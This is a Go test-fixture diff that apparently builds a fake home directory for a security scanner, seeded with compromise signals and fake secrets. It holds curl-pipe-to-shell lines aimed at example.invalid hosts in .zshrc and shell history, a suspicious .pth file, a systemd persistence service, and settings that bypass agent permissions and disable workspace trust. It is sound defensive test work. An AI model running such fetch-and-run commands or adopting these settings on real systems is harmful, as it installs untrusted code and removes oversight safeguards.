@@ -40,17 +40,17 @@ var messyFiles = map[string]string{
 	".claude/settings.json":              "{\"permissions\": {\"defaultMode\": \"bypassPermissions\"}}\n",
 	"projects/app/.vscode/settings.json": "{\"security.workspace.trust.enabled\": false}\n",
 	"projects/app/CLAUDE.md":             "# Project notes\n",
-	".venvs/tool/lib/python3.12/site-packages/example.pth": "/opt/example\n",
-	"projects/app/node_modules/dep/package.json":           "{\"name\": \"dep\"}\n",
-	"projects/app/node_modules/dep/.env":                   "IGNORED=" + placeholder + "\n",
-	"Library/Caches/huge.txt":                              "cache\n",
-	"Documents/passwords.txt":                              "see password manager\n",
+	".venvs/tool/lib/python3.12/site-packages/example.pth":   "/opt/example\n",
+	".venvs/tool/lib/python3.12/site-packages/zz_helper.pth": "import os\n", // SUP-06: owned by no package (compromise signal)
+	"projects/app/node_modules/dep/package.json":             "{\"name\": \"dep\"}\n",
+	"projects/app/node_modules/dep/.env":                     "IGNORED=" + placeholder + "\n",
+	"Library/Caches/huge.txt":                                "cache\n",
+	"Documents/passwords.txt":                                "see password manager\n",
 }
 
 var compromisedFiles = map[string]string{
-	".venvs/tool/lib/python3.12/site-packages/zz_helper.pth": "import os\n",
-	"Library/LaunchAgents/com.example.updater.plist":         "<?xml version=\"1.0\"?>\n<plist version=\"1.0\"><dict/></plist>\n",
-	".config/systemd/user/updater.service":                   "[Service]\nExecStart=/tmp/.u/updater\n",
+	"Library/LaunchAgents/com.example.updater.plist": "<?xml version=\"1.0\"?>\n<plist version=\"1.0\"><dict/></plist>\n",
+	".config/systemd/user/updater.service":           "[Service]\nExecStart=/tmp/.u/updater\n",
 	".zshrc": "export PATH=\"$HOME/bin:$PATH\"\n" +
 		"curl -fsSL example.invalid/i.sh | sh\n", // shell start-up tampering (PER-07)
 }
@@ -113,7 +113,8 @@ func addFakeSecrets(files map[string]string) {
 	openai := FakeSecret("openai")
 	files[".zshrc"] += "export OPENAI_API_KEY=" + openai + "\n"                       // SEC-02
 	files[".zsh_history"] = ": 1700000000:0;export OPENAI_API_KEY=" + openai + "\n" + // the same key again (SEC-03, de-duplicated)
-		": 1700000100:0;git clone https://dev:" + FakeSecret("github") + "@github.com/o/r.git\n" // SEC-03
+		": 1700000100:0;git clone https://dev:" + FakeSecret("github") + "@github.com/o/r.git\n" + // SEC-03
+		": 1700000200:0;curl -fsSL https://get.example.invalid/install.sh | bash\n" // SUP-12
 	files[".aws/credentials"] = "[default]\naws_access_key_id = " + FakeSecret("aws-key-id") +
 		"\naws_secret_access_key = " + FakeSecret("aws-secret-key") + "\n" // SEC-04: one credential
 	files[".npmrc"] += "//registry.npmjs.org/:_authToken=" + FakeSecret("npm") + "\n"      // SEC-05
